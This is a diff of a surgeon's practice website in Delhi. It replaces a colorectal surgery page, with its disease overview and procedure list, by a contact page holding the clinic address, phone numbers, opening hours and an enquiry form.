                 </svg></span></span></a><button class="ast-menu-toggle" aria-expanded="false" aria-label="Toggle Menu"><span class="ast-icon icon-arrow"><svg class="ast-arrow-svg" xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" version="1.1" x="0px" y="0px" width="26px" height="16.043px" viewBox="57 35.171 26 16.043" enable-background="new 57 35.171 26 16.043" xml:space="preserve">
                 <path d="M57.5,38.193l12.5,12.5l12.5-12.5l-2.5-2.5l-10,10l-10-10L57.5,38.193z" />
@@ -590,7 +590,7 @@ class="hfeed site" id="page">
 	<li class="menu-item menu-item-type-post_type menu-item-object-page menu-item-1720"><a href="/services/appendix-surgeon-in-delhi/" class="menu-link"><span class="ast-icon icon-arrow"><svg class="ast-arrow-svg" xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" version="1.1" x="0px" y="0px" width="26px" height="16.043px" viewBox="57 35.171 26 16.043" enable-background="new 57 35.171 26 16.043" xml:space="preserve">
                 <path d="M57.5,38.193l12.5,12.5l12.5-12.5l-2.5-2.5l-10,10l-10-10L57.5,38.193z" />
                 </svg></span>Appendix Surgery</a></li>
-	<li class="menu-item menu-item-type-post_type menu-item-object-page current-menu-item page_item page-item-1659 current_page_item menu-item-1721"><a href="/services/colorectal-surgeon-in-delhi/" aria-current="page" class="menu-link"><span class="ast-icon icon-arrow"><svg class="ast-arrow-svg" xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" version="1.1" x="0px" y="0px" width="26px" height="16.043px" viewBox="57 35.171 26 16.043" enable-background="new 57 35.171 26 16.043" xml:space="preserve">
+	<li class="menu-item menu-item-type-post_type menu-item-object-page menu-item-1721"><a href="/services/colorectal-surgeon-in-delhi/" class="menu-link"><span class="ast-icon icon-arrow"><svg class="ast-arrow-svg" xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" version="1.1" x="0px" y="0px" width="26px" height="16.043px" viewBox="57 35.171 26 16.043" enable-background="new 57 35.171 26 16.043" xml:space="preserve">
                 <path d="M57.5,38.193l12.5,12.5l12.5-12.5l-2.5-2.5l-10,10l-10-10L57.5,38.193z" />
                 </svg></span>Colorectal Surgery</a></li>
 	<li class="menu-item menu-item-type-post_type menu-item-object-page menu-item-1722"><a href="/services/hernia-surgeon-in-delhi/" class="menu-link"><span class="ast-icon icon-arrow"><svg class="ast-arrow-svg" xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" version="1.1" x="0px" y="0px" width="26px" height="16.043px" viewBox="57 35.171 26 16.043" enable-background="new 57 35.171 26 16.043" xml:space="preserve">
@@ -604,7 +604,7 @@ class="hfeed site" id="page">
                 </svg></span>More Services</a></li>
 </ul>
 </li>
-<li class="menu-item menu-item-type-post_type menu-item-object-page menu-item-1725"><a href="/contact-us/" class="menu-link">Contact Us</a></li>
+<li class="menu-item menu-item-type-post_type menu-item-object-page current-menu-item page_item page-item-312 current_page_item menu-item-1725"><a href="/contact-us/" aria-current="page" class="menu-link">Contact Us</a></li>
 </ul></div></nav></div></div>		</div>
 					</div>
 			</div>
@@ -618,7 +618,7 @@ class="hfeed site" id="page">
 		
 					<main id="main" class="site-main">
 				<article
-class="post-1659 page type-page status-publish ast-article-single" id="post-1659" itemtype="https://schema.org/CreativeWork" itemscope="itemscope">
+class="post-312 page type-page status-publish ast-article-single" id="post-312" itemtype="https://schema.org/CreativeWork" itemscope="itemscope">
 	
 				<header class="entry-header ast-no-title ast-header-without-markup">
 							</header> <!-- .entry-header -->
@@ -627,24 +627,127 @@ class="post-1659 page type-page status-publish ast-article-single" id="post-1659
 	itemprop="text">
 
 	
-			<div data-elementor-type="wp-page" data-elementor-id="1659" class="elementor elementor-1659">
-						<section class="elementor-section elementor-top-section elementor-element elementor-element-1f01039 elementor-section-boxed elementor-section-height-default elementor-section-height-default" data-id="1f01039" data-element_type="section" data-e-type="section" data-settings="{&quot;background_background&quot;:&quot;classic&quot;}">
+			<div data-elementor-type="wp-page" data-elementor-id="312" class="elementor elementor-312">
+						<section class="elementor-section elementor-top-section elementor-element elementor-element-122ebf0 elementor-section-boxed elementor-section-height-default elementor-section-height-default" data-id="122ebf0" data-element_type="section" data-e-type="section" data-settings="{&quot;background_background&quot;:&quot;classic&quot;}">
 						<div class="elementor-container elementor-column-gap-default">
-					<div class="elementor-column elementor-col-100 elementor-top-column elementor-element elementor-element-9d76edb" data-id="9d76edb" data-element_type="column" data-e-type="column">
+					<div class="elementor-column elementor-col-100 elementor-top-column elementor-element elementor-element-3d227c8" data-id="3d227c8" data-element_type="column" data-e-type="column">
 			<div class="elementor-widget-wrap elementor-element-populated">
-						<div class="elementor-element elementor-element-ca33609 elementor-widget elementor-widget-heading" data-id="ca33609" data-element_type="widget" data-e-type="widget" data-widget_type="heading.default">
+						<div class="elementor-element elementor-element-5340f2f elementor-widget elementor-widget-heading" data-id="5340f2f" data-element_type="widget" data-e-type="widget" data-widget_type="heading.default">
 				<div class="elementor-widget-container">
-					<h1 class="elementor-heading-title elementor-size-default">Leading Colorectal Surgeon in Delhi: Dr. Pawanindra Lal<span style="font-style: inherit;text-transform: uppercase"></span></h1>				</div>
+					<h1 class="elementor-heading-title elementor-size-default">Contact</h1>				</div>
 				</div>
 					</div>
 		</div>
 					</div>
 		</section>
-				<section class="elementor-section elementor-top-section elementor-element elementor-element-15f0f7c elementor-section-boxed elementor-section-height-default elementor-section-height-default" data-id="15f0f7c" data-element_type="section" data-e-type="section">
+				<section class="elementor-section elementor-top-section elementor-element elementor-element-f2d0299 elementor-section-boxed elementor-section-height-default elementor-section-height-default" data-id="f2d0299" data-element_type="section" data-e-type="section">
 						<div class="elementor-container elementor-column-gap-default">
-					<div class="elementor-column elementor-col-100 elementor-top-column elementor-element elementor-element-1aa4533" data-id="1aa4533" data-element_type="column" data-e-type="column">
+					<div class="elementor-column elementor-col-100 elementor-top-column elementor-element elementor-element-0732f51" data-id="0732f51" data-element_type="column" data-e-type="column">
 			<div class="elementor-widget-wrap elementor-element-populated">
-						<div class="elementor-element elementor-element-e89df5c elementor-widget elementor-widget-spacer" data-id="e89df5c" data-element_type="widget" data-e-type="widget" data-widget_type="spacer.default">
+						<div class="elementor-element elementor-element-b5622f3 elementor-widget elementor-widget-spacer" data-id="b5622f3" data-element_type="widget" data-e-type="widget" data-widget_type="spacer.default">
+				<div class="elementor-widget-container">
+							<div class="elementor-spacer">
+			<div class="elementor-spacer-inner"></div>
+		</div>
+						</div>
+				</div>
+				<div class="elementor-element elementor-element-7e17518 elementor-widget elementor-widget-text-editor" data-id="7e17518" data-element_type="widget" data-e-type="widget" data-widget_type="text-editor.default">
+				<div class="elementor-widget-container">
+									<p>Get in Touch</p>								</div>
+				</div>
+				<div class="elementor-element elementor-element-b85fc9c elementor-widget elementor-widget-heading" data-id="b85fc9c" data-element_type="widget" data-e-type="widget" data-widget_type="heading.default">
+				<div class="elementor-widget-container">
+					<h2 class="elementor-heading-title elementor-size-default">Contact Us to Get Better Information</h2>				</div>
+				</div>
+					</div>
+		</div>
+					</div>
+		</section>
+				<section class="elementor-section elementor-top-section elementor-element elementor-element-8c96ee5 elementor-section-full_width elementor-section-height-default elementor-section-height-default" data-id="8c96ee5" data-element_type="section" data-e-type="section" data-settings="{&quot;shape_divider_bottom&quot;:&quot;wave-brush&quot;}">
+					<div class="elementor-shape elementor-shape-bottom" aria-hidden="true" data-negative="false">
+			<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 283.5 27.8" preserveAspectRatio="none">
+	<path class="elementor-shape-fill" d="M283.5,9.7c0,0-7.3,4.3-14,4.6c-6.8,0.3-12.6,0-20.9-1.5c-11.3-2-33.1-10.1-44.7-5.7	s-12.1,4.6-18,7.4c-6.6,3.2-20,9.6-36.6,9.3C131.6,23.5,99.5,7.2,86.3,8c-1.4,0.1-6.6,0.8-10.5,2c-3.8,1.2-9.4,3.8-17,4.7	c-3.2,0.4-8.3,1.1-14.2,0.9c-1.5-0.1-6.3-0.4-12-1.6c-5.7-1.2-11-3.1-15.8-3.7C6.5,9.2,0,10.8,0,10.8V0h283.5V9.7z M260.8,11.3	c-0.7-1-2-0.4-4.3-0.4c-2.3,0-6.1-1.2-5.8-1.1c0.3,0.1,3.1,1.5,6,1.9C259.7,12.2,261.4,12.3,260.8,11.3z M242.4,8.6	c0,0-2.4-0.2-5.6-0.9c-3.2-0.8-10.3-2.8-15.1-3.5c-8.2-1.1-15.8,0-15.1,0.1c0.8,0.1,9.6-0.6,17.6,1.1c3.3,0.7,9.3,2.2,12.4,2.7	C239.9,8.7,242.4,8.6,242.4,8.6z M185.2,8.5c1.7-0.7-13.3,4.7-18.5,6.1c-2.1,0.6-6.2,1.6-10,2c-3.9,0.4-8.9,0.4-8.8,0.5	c0,0.2,5.8,0.8,11.2,0c5.4-0.8,5.2-1.1,7.6-1.6C170.5,14.7,183.5,9.2,185.2,8.5z M199.1,6.9c0.2,0-0.8-0.4-4.8,1.1	c-4,1.5-6.7,3.5-6.9,3.7c-0.2,0.1,3.5-1.8,6.6-3C197,7.5,199,6.9,199.1,6.9z M283,6c-0.1,0.1-1.9,1.1-4.8,2.5s-6.9,2.8-6.7,2.7	c0.2,0,3.5-0.6,7.4-2.5C282.8,6.8,283.1,5.9,283,6z M31.3,11.6c0.1-0.2-1.9-0.2-4.5-1.2s-5.4-1.6-7.8-2C15,7.6,7.3,8.5,7.7,8.6	C8,8.7,15.9,8.3,20.2,9.3c2.2,0.5,2.4,0.5,5.7,1.6S31.2,11.9,31.3,11.6z M73,9.2c0.4-0.1,3.5-1.6,8.4-2.6c4.9-1.1,8.9-0.5,8.9-0.8	c0-0.3-1-0.9-6.2-0.3S72.6,9.3,73,9.2z M71.6,6.7C71.8,6.8,75,5.4,77.3,5c2.3-0.3,1.9-0.5,1.9-0.6c0-0.1-1.1-0.2-2.7,0.2	C74.8,5.1,71.4,6.6,71.6,6.7z M93.6,4.4c0.1,0.2,3.5,0.8,5.6,1.8c2.1,1,1.8,0.6,1.9,0.5c0.1-0.1-0.8-0.8-2.4-1.3	C97.1,4.8,93.5,4.2,93.6,4.4z M65.4,11.1c-0.1,0.3,0.3,0.5,1.9-0.2s2.6-1.3,2.2-1.2s-0.9,0.4-2.5,0.8C65.3,10.9,65.5,10.8,65.4,11.1	z M34.5,12.4c-0.2,0,2.1,0.8,3.3,0.9c1.2,0.1,2,0.1,2-0.2c0-0.3-0.1-0.5-1.6-0.4C36.6,12.8,34.7,12.4,34.5,12.4z M152.2,21.1	c-0.1,0.1-2.4-0.3-7.5-0.3c-5,0-13.6-2.4-17.2-3.5c-3.6-1.1,10,3.9,16.5,4.1C150.5,21.6,152.3,21,152.2,21.1z"/>
+	<path class="elementor-shape-fill" d="M269.6,18c-0.1-0.1-4.6,0.3-7.2,0c-7.3-0.7-17-3.2-16.6-2.9c0.4,0.3,13.7,3.1,17,3.3	C267.7,18.8,269.7,18,269.6,18z"/>
+	<path class="elementor-shape-fill" d="M227.4,9.8c-0.2-0.1-4.5-1-9.5-1.2c-5-0.2-12.7,0.6-12.3,0.5c0.3-0.1,5.9-1.8,13.3-1.2	S227.6,9.9,227.4,9.8z"/>
+	<path class="elementor-shape-fill" d="M204.5,13.4c-0.1-0.1,2-1,3.2-1.1c1.2-0.1,2,0,2,0.3c0,0.3-0.1,0.5-1.6,0.4	C206.4,12.9,204.6,13.5,204.5,13.4z"/>
+	<path class="elementor-shape-fill" d="M201,10.6c0-0.1-4.4,1.2-6.3,2.2c-1.9,0.9-6.2,3.1-6.1,3.1c0.1,0.1,4.2-1.6,6.3-2.6	S201,10.7,201,10.6z"/>
+	<path class="elementor-shape-fill" d="M154.5,26.7c-0.1-0.1-4.6,0.3-7.2,0c-7.3-0.7-17-3.2-16.6-2.9c0.4,0.3,13.7,3.1,17,3.3	C152.6,27.5,154.6,26.8,154.5,26.7z"/>
+	<path class="elementor-shape-fill" d="M41.9,19.3c0,0,1.2-0.3,2.9-0.1c1.7,0.2,5.8,0.9,8.2,0.7c4.2-0.4,7.4-2.7,7-2.6	c-0.4,0-4.3,2.2-8.6,1.9c-1.8-0.1-5.1-0.5-6.7-0.4S41.9,19.3,41.9,19.3z"/>
+	<path class="elementor-shape-fill" d="M75.5,12.6c0.2,0.1,2-0.8,4.3-1.1c2.3-0.2,2.1-0.3,2.1-0.5c0-0.1-1.8-0.4-3.4,0	C76.9,11.5,75.3,12.5,75.5,12.6z"/>
+	<path class="elementor-shape-fill" d="M15.6,13.2c0-0.1,4.3,0,6.7,0.5c2.4,0.5,5,1.9,5,2c0,0.1-2.7-0.8-5.1-1.4	C19.9,13.7,15.7,13.3,15.6,13.2z"/>
+</svg>		</div>
+					<div class="elementor-container elementor-column-gap-default">
+					<div class="elementor-column elementor-col-33 elementor-top-column elementor-element elementor-element-f2b6108" data-id="f2b6108" data-element_type="column" data-e-type="column">
+			<div class="elementor-widget-wrap elementor-element-populated">
+						<div class="elementor-element elementor-element-3db54ab elementor-view-stacked elementor-shape-rounded elementor-widget elementor-widget-icon" data-id="3db54ab" data-element_type="widget" data-e-type="widget" data-widget_type="icon.default">
+				<div class="elementor-widget-container">
+							<div class="elementor-icon-wrapper">
+			<div class="elementor-icon">
+			<svg aria-hidden="true" class="e-font-icon-svg e-fas-location-arrow" viewBox="0 0 512 512" xmlns="http://www.w3.org/2000/svg"><path d="M444.52 3.52L28.74 195.42c-47.97 22.39-31.98 92.75 19.19 92.75h175.91v175.91c0 51.17 70.36 67.17 92.75 19.19l191.9-415.78c15.99-38.39-25.59-79.97-63.97-63.97z"></path></svg>			</div>
+		</div>
+						</div>
+				</div>
+				<div class="elementor-element elementor-element-eb1d78e elementor-widget elementor-widget-heading" data-id="eb1d78e" data-element_type="widget" data-e-type="widget" data-widget_type="heading.default">
+				<div class="elementor-widget-container">
+					<h4 class="elementor-heading-title elementor-size-default">Address</h4>				</div>
+				</div>
+				<div class="elementor-element elementor-element-3fc2bf1 elementor-widget elementor-widget-text-editor" data-id="3fc2bf1" data-element_type="widget" data-e-type="widget" data-widget_type="text-editor.default">
+				<div class="elementor-widget-container">
+									<p>2nd Floor, Indraprastha Apollo Hospital, Room No. 1257, Gate No. 10, New Delhi, Delhi 110076.</p>								</div>
+				</div>
+					</div>
+		</div>
+				<div class="elementor-column elementor-col-33 elementor-top-column elementor-element elementor-element-01165e7" data-id="01165e7" data-element_type="column" data-e-type="column">
+			<div class="elementor-widget-wrap elementor-element-populated">
+						<div class="elementor-element elementor-element-b15148c elementor-view-stacked elementor-shape-rounded elementor-widget elementor-widget-icon" data-id="b15148c" data-element_type="widget" data-e-type="widget" data-widget_type="icon.default">
+				<div class="elementor-widget-container">
+							<div class="elementor-icon-wrapper">
+			<div class="elementor-icon">
+			<i aria-hidden="true" class="icon icon-message-1"></i>			</div>
+		</div>
+						</div>
+				</div>
+				<div class="elementor-element elementor-element-8dffb47 elementor-widget elementor-widget-heading" data-id="8dffb47" data-element_type="widget" data-e-type="widget" data-widget_type="heading.default">
+				<div class="elementor-widget-container">
+					<h4 class="elementor-heading-title elementor-size-default">Contact</h4>				</div>
+				</div>
+				<div class="elementor-element elementor-element-6ed546a elementor-widget elementor-widget-text-editor" data-id="6ed546a" data-element_type="widget" data-e-type="widget" data-widget_type="text-editor.default">
+				<div class="elementor-widget-container">
+									<p>Phone: +91 6284688149,<br />011-23239279</p><p>Gmail: profplal@gmail.com</p>								</div>
+				</div>
+					</div>
+		</div>
+				<div class="elementor-column elementor-col-33 elementor-top-column elementor-element elementor-element-947218b" data-id="947218b" data-element_type="column" data-e-type="column">
+			<div class="elementor-widget-wrap elementor-element-populated">
+						<div class="elementor-element elementor-element-6484c8c elementor-view-stacked elementor-shape-rounded elementor-widget elementor-widget-icon" data-id="6484c8c" data-element_type="widget" data-e-type="widget" data-widget_type="icon.default">
+				<div class="elementor-widget-container">
+							<div class="elementor-icon-wrapper">
+			<div class="elementor-icon">
+			<i aria-hidden="true" class="icon icon-timing"></i>			</div>
+		</div>
+						</div>
+				</div>
+				<div class="elementor-element elementor-element-dfae785 elementor-widget elementor-widget-heading" data-id="dfae785" data-element_type="widget" data-e-type="widget" data-widget_type="heading.default">
+				<div class="elementor-widget-container">
+					<h4 class="elementor-heading-title elementor-size-default">Open Hours</h4>				</div>
+				</div>
+				<div class="elementor-element elementor-element-a93d322 elementor-widget elementor-widget-text-editor" data-id="a93d322" data-element_type="widget" data-e-type="widget" data-widget_type="text-editor.default">
+				<div class="elementor-widget-container">
+									<i class="fa fa-clock-o" aria-hidden="true"></i> Mon to Fri : 9 AM &#8211; 5 PM
+<br>
+<i class="fa fa-clock-o" aria-hidden="true"></i> Saturday: 9 AM &#8211; 1 PM
+<br>
+<i class="fa fa-clock-o" aria-hidden="true"></i> Sunday: Closed								</div>
+				</div>
+					</div>
+		</div>
+					</div>
+		</section>
+				<section class="elementor-section elementor-top-section elementor-element elementor-element-dd9bc91 elementor-section-boxed elementor-section-height-default elementor-section-height-default" data-id="dd9bc91" data-element_type="section" data-e-type="section">
+						<div class="elementor-container elementor-column-gap-default">
+					<div class="elementor-column elementor-col-100 elementor-top-column elementor-element elementor-element-0a7c91c" data-id="0a7c91c" data-element_type="column" data-e-type="column">
+			<div class="elementor-widget-wrap elementor-element-populated">
+						<div class="elementor-element elementor-element-36881d2 elementor-widget elementor-widget-spacer" data-id="36881d2" data-element_type="widget" data-e-type="widget" data-widget_type="spacer.default">
 				<div class="elementor-widget-container">
 							<div class="elementor-spacer">
 			<div class="elementor-spacer-inner"></div>
@@ -655,674 +758,28 @@ class="post-1659 page type-page status-publish ast-article-single" id="post-1659
 		</div>
 					</div>
 		</section>
-				<section class="elementor-section elementor-top-section elementor-element elementor-element-88a3c94 elementor-section-boxed elementor-section-height-default elementor-section-height-default" data-id="88a3c94" data-element_type="section" data-e-type="section">
+				<section class="elementor-section elementor-top-section elementor-element elementor-element-245f4e5 elementor-section-boxed elementor-section-height-default elementor-section-height-default" data-id="245f4e5" data-element_type="section" data-e-type="section">
 						<div class="elementor-container elementor-column-gap-default">
-					<div class="elementor-column elementor-col-50 elementor-top-column elementor-element elementor-element-69656e4" data-id="69656e4" data-element_type="column" data-e-type="column">
+					<div class="elementor-column elementor-col-50 elementor-top-column elementor-element elementor-element-8ebdfd8" data-id="8ebdfd8" data-element_type="column" data-e-type="column">
 			<div class="elementor-widget-wrap elementor-element-populated">
-						<div class="elementor-element elementor-element-61be2f0 elementor-widget elementor-widget-heading" data-id="61be2f0" data-element_type="widget" data-e-type="widget" data-widget_type="heading.default">
+						<div class="elementor-element elementor-element-8ae96db elementor-widget elementor-widget-wpforms" data-id="8ae96db" data-element_type="widget" data-e-type="widget" data-widget_type="wpforms.default">
 				<div class="elementor-widget-container">
-					<h2 class="elementor-heading-title elementor-size-default">Understanding Colorectal Diseases</h2>				</div>
-				</div>
-				<div class="elementor-element elementor-element-4287169 elementor-widget elementor-widget-text-editor" data-id="4287169" data-element_type="widget" data-e-type="widget" data-widget_type="text-editor.default">
-				<div class="elementor-widget-container">
-									<p class="" data-start="326" data-end="731">Colorectal diseases refer to a wide range of conditions that affect the colon (large intestine) and rectum — key parts of the body’s digestive system responsible for absorbing water and expelling solid waste. When these areas become inflamed, infected, or develop abnormal growths, it can lead to pain, altered bowel function, and even life-threatening complications like cancer if left untreated.</p>								</div>
+					<div class="wpforms-container " id="wpforms-66"><form id="wpforms-form-66" class="wpforms-validate wpforms-form wpforms-ajax-form" data-formid="66" method="post" enctype="multipart/form-data" action="/contact-us/" data-token="f5af8f1e1270faf1edfac7ac4cf06226" data-token-time="1781543433"><noscript class="wpforms-error-noscript">Please enable JavaScript in your browser to complete this form.</noscript><div class="wpforms-field-container"><div id="wpforms-66-field_5-container" class="wpforms-field wpforms-field-name" data-field-id="5"><label class="wpforms-field-label wpforms-label-hide" for="wpforms-66-field_5">Name <span class="wpforms-required-label">*</span></label><input type="text" id="wpforms-66-field_5" class="wpforms-field-large wpforms-field-required" name="wpforms[fields][5]" placeholder="Name" required></div><div id="wpforms-66-field_1-container" class="wpforms-field wpforms-field-email" data-field-id="1"><label class="wpforms-field-label wpforms-label-hide" for="wpforms-66-field_1">Email <span class="wpforms-required-label">*</span></label><input type="email" id="wpforms-66-field_1" class="wpforms-field-large wpforms-field-required" name="wpforms[fields][1]" placeholder="Email" spellcheck="false" required></div><div id="wpforms-66-field_7-container" class="wpforms-field wpforms-field-number" data-field-id="7"><label class="wpforms-field-label wpforms-label-hide" for="wpforms-66-field_7">Phone <span class="wpforms-required-label">*</span></label><input type="number" id="wpforms-66-field_7" class="wpforms-field-large wpforms-field-required" name="wpforms[fields][7]" placeholder="Phone" step="any" required></div><div id="wpforms-66-field_2-container" class="wpforms-field wpforms-field-textarea" data-field-id="2"><label class="wpforms-field-label wpforms-label-hide" for="wpforms-66-field_2">Comment or Message <span class="wpforms-required-label">*</span></label><textarea id="wpforms-66-field_2" class="wpforms-field-medium wpforms-field-required" name="wpforms[fields][2]" placeholder="Message" required></textarea></div></div><!-- .wpforms-field-container --><div class="dpdp-consent-wrap"><label class="dpdp-consent-label" for="dpdp-consent-1"><input type="checkbox" id="dpdp-consent-1" name="dpdp_consent" class="dpdp-consent-checkbox" required /><span>I consent to the processing of my personal data for this enquiry in accordance with the <a href="/privacy-policy/" target="_blank" rel="noopener">Privacy Policy</a> (DPDP Act, 2023).</span></label></div><div class="wpforms-submit-container" ><input type="hidden" name="wpforms[id]" value="66"><input type="hidden" name="page_title" value="Contact Us"><input type="hidden" name="page_url" value="https://pawanindralal.com/contact-us/"><input type="hidden" name="url_referer" value=""><input type="hidden" name="page_id" value="312"><input type="hidden" name="wpforms[post_id]" value="312"><button type="submit" name="wpforms[submit]" id="wpforms-submit-66" class="wpforms-submit" data-alt-text="Sending..." data-submit-text="Submit" aria-live="assertive" value="wpforms-submit">Submit</button><img decoding="async" src="/wp-content/plugins/wpforms-lite/assets/images/submit-spin.svg" class="wpforms-submit-spinner" style="display: none;" width="26" height="26" alt="Loading"></div></form></div>  <!-- .wpforms-container -->				</div>
 				</div>
 					</div>
 		</div>
-				<div class="elementor-column elementor-col-50 elementor-top-column elementor-element elementor-element-e405e78" data-id="e405e78" data-element_type="column" data-e-type="column">
+				<div class="elementor-column elementor-col-50 elementor-top-column elementor-element elementor-element-ecc91eb" data-id="ecc91eb" data-element_type="column" data-e-type="column">
 			<div class="elementor-widget-wrap elementor-element-populated">
-						<div class="elementor-element elementor-element-a6c2da0 elementor-widget elementor-widget-image" data-id="a6c2da0" data-element_type="widget" data-e-type="widget" data-settings="{&quot;_animation&quot;:&quot;none&quot;}" data-widget_type="image.default">
-				<div class="elementor-widget-container">
-															<img fetchpriority="high" decoding="async" width="800" height="450" src="/wp-content/uploads/2025/05/dt_191023_colon_colorectal_cancer_800x450.avif" class="attachment-full size-full wp-image-1983" alt="" srcset="/wp-content/uploads/2025/05/dt_191023_colon_colorectal_cancer_800x450.avif 800w, /wp-content/uploads/2025/05/dt_191023_colon_colorectal_cancer_800x450-300x169.avif 300w, /wp-content/uploads/2025/05/dt_191023_colon_colorectal_cancer_800x450-768x432.avif 768w" sizes="(max-width: 800px) 100vw, 800px" />															</div>
-				</div>
-					</div>
-		</div>
-					</div>
-		</section>
-				<section class="elementor-section elementor-top-section elementor-element elementor-element-2f9aa8d elementor-section-boxed elementor-section-height-default elementor-section-height-default" data-id="2f9aa8d" data-element_type="section" data-e-type="section">
-						<div class="elementor-container elementor-column-gap-default">
-					<div class="elementor-column elementor-col-100 elementor-top-column elementor-element elementor-element-e65a485" data-id="e65a485" data-element_type="column" data-e-type="column">
-			<div class="elementor-widget-wrap elementor-element-populated">
-						<div class="elementor-element elementor-element-18078da elementor-widget elementor-widget-spacer" data-id="18078da" data-element_type="widget" data-e-type="widget" data-widget_type="spacer.default">
-				<div class="elementor-widget-container">
-							<div class="elementor-spacer">
-			<div class="elementor-spacer-inner"></div>
-		</div>
-						</div>
-				</div>
-					</div>
-		</div>
-					</div>
-		</section>
-				<section class="elementor-section elementor-top-section elementor-element elementor-element-60ec7ba elementor-section-content-middle elementor-section-boxed elementor-section-height-default elementor-section-height-default" data-id="60ec7ba" data-element_type="section" data-e-type="section" data-settings="{&quot;background_background&quot;:&quot;classic&quot;}">
-						<div class="elementor-container elementor-column-gap-wide">
-					<div class="elementor-column elementor-col-50 elementor-top-column elementor-element elementor-element-94ba74b" data-id="94ba74b" data-element_type="column" data-e-type="column">
-			<div class="elementor-widget-wrap elementor-element-populated">
-						<div class="elementor-element elementor-element-7132fb0 elementor-widget__width-auto elementor-widget-tablet__width-initial elementor-widget elementor-widget-text-editor" data-id="7132fb0" data-element_type="widget" data-e-type="widget" data-widget_type="text-editor.default">
-				<div class="elementor-widget-container">
-									<p><b>Get back to your best with our Leading Colorectal Surgeon in Delhi. Schedule an appointment!</b></p>								</div>
-				</div>
-					</div>
-		</div>
-				<div class="elementor-column elementor-col-50 elementor-top-column elementor-element elementor-element-49de2f5" data-id="49de2f5" data-element_type="column" data-e-type="column">
-			<div class="elementor-widget-wrap elementor-element-populated">
-						<div class="elementor-element elementor-element-09c29c6 elementor-align-center elementor-widget elementor-widget-button" data-id="09c29c6" data-element_type="widget" data-e-type="widget" data-widget_type="button.default">
-				<div class="elementor-widget-container">
-									<div class="elementor-button-wrapper">
-					<a class="elementor-button elementor-button-link elementor-size-sm" href="https://wa.me/919891209609" target="_blank" rel="noopener">
-						<span class="elementor-button-content-wrapper">
-									<span class="elementor-button-text">Book Now</span>
-					</span>
-					</a>
-				</div>
-								</div>
-				</div>
-					</div>
-		</div>
-					</div>
-		</section>
-				<section class="elementor-section elementor-top-section elementor-element elementor-element-31fc559 elementor-section-boxed elementor-section-height-default elementor-section-height-default" data-id="31fc559" data-element_type="section" data-e-type="section" data-settings="{&quot;background_background&quot;:&quot;classic&quot;}">
-						<div class="elementor-container elementor-column-gap-default">
-					<div class="elementor-column elementor-col-100 elementor-top-column elementor-element elementor-element-c7d13d3" data-id="c7d13d3" data-element_type="column" data-e-type="column">
-			<div class="elementor-widget-wrap elementor-element-populated">
-						<div class="elementor-element elementor-element-31bc994 elementor-widget elementor-widget-spacer" data-id="31bc994" data-element_type="widget" data-e-type="widget" data-widget_type="spacer.default">
-				<div class="elementor-widget-container">
-							<div class="elementor-spacer">
-			<div class="elementor-spacer-inner"></div>
-		</div>
-						</div>
-				</div>
-				<div class="elementor-element elementor-element-d68a644 elementor-widget elementor-widget-heading" data-id="d68a644" data-element_type="widget" data-e-type="widget" data-widget_type="heading.default">
-				<div class="elementor-widget-container">
-					<h2 class="elementor-heading-title elementor-size-default">What are Colorectal Diseases?</h2>				</div>
-				</div>
-				<div class="elementor-element elementor-element-a9d5fa9 elementor-widget-divider--view-line elementor-widget elementor-widget-divider" data-id="a9d5fa9" data-element_type="widget" data-e-type="widget" data-widget_type="divider.default">
-				<div class="elementor-widget-container">
-							<div class="elementor-divider">
-			<span class="elementor-divider-separator">
-						</span>
-		</div>
-						</div>
-				</div>
-				<div class="elementor-element elementor-element-d063875 elementor-widget elementor-widget-text-editor" data-id="d063875" data-element_type="widget" data-e-type="widget" data-widget_type="text-editor.default">
-				<div class="elementor-widget-container">
-									<p class="" data-start="699" data-end="1111">Colorectal diseases refer to any medical condition that impacts the colon, rectum, or both. These conditions can range from mild and treatable disorders like hemorrhoids and polyps to life-threatening diseases like colorectal cancer. Depending on the severity, some conditions can be managed with medication and lifestyle changes, while others may require colorectal surgery in Delhi for effective treatment.</p><p class="" data-start="1047" data-end="1082">Let&#8217;s discuss the types of Colorectal Surgery:</p><ul><li style="list-style-type: none;"><ul><li data-start="493" data-end="596"><p data-start="495" data-end="596"><strong data-start="495" data-end="530">Laparoscopic Left Hemicolectomy</strong> – Removal of the left side of the colon for similar conditions.</p></li><li data-start="493" data-end="596"><strong data-start="357" data-end="393">Laparoscopic Right Hemicolectomy</strong>* – Removal of the right side of the colon, usually for cancer, large polyps, or Crohn’s disease.</li></ul></li><li style="list-style-type: none;"> <ul><li data-start="597" data-end="713"><p data-start="599" data-end="713"><strong data-start="599" data-end="631">Laparoscopic Total Colectomy</strong> – Removal of the entire colon, often for ulcerative colitis or multiple polyps.</p></li><li data-start="597" data-end="713"><strong data-start="0" data-end="28" data-is-only-node="">Stapler Hemorrhoidectomy:</strong> It is a minimally invasive surgical procedure that uses a stapling device to remove and reposition prolapsed hemorrhoidal tissue with less pain and faster recovery.<br /><br /></li><li data-start="714" data-end="825"><p data-start="716" data-end="825"><strong data-start="716" data-end="765">Laparoscopic Abdominoperineal Resection (APR)</strong>* – Removal of the rectum and anus for low rectal cancers.</p></li><li data-start="826" data-end="969"><p data-start="828" data-end="969"><strong data-start="828" data-end="881">Laparoscopic Low and Ultra-Low Anterior Resection</strong>* – Removal of part of the rectum, preserving the anus, for mid or low rectal cancers.</p></li><li data-start="970" data-end="1062"><p data-start="972" data-end="1062"><strong data-start="972" data-end="1001">Laparoscopic Bowel Repair</strong> – Surgical repair of injured or perforated bowel segments.</p></li></ul></li></ul>								</div>
-				</div>
-					</div>
-		</div>
-					</div>
-		</section>
-				<section class="elementor-section elementor-top-section elementor-element elementor-element-470e310 elementor-section-boxed elementor-section-height-default elementor-section-height-default" data-id="470e310" data-element_type="section" data-e-type="section" data-settings="{&quot;background_background&quot;:&quot;classic&quot;}">
-						<div class="elementor-container elementor-column-gap-default">
-					<div class="elementor-column elementor-col-100 elementor-top-column elementor-element elementor-element-8b122bb" data-id="8b122bb" data-element_type="column" data-e-type="column">
-			<div class="elementor-widget-wrap elementor-element-populated">
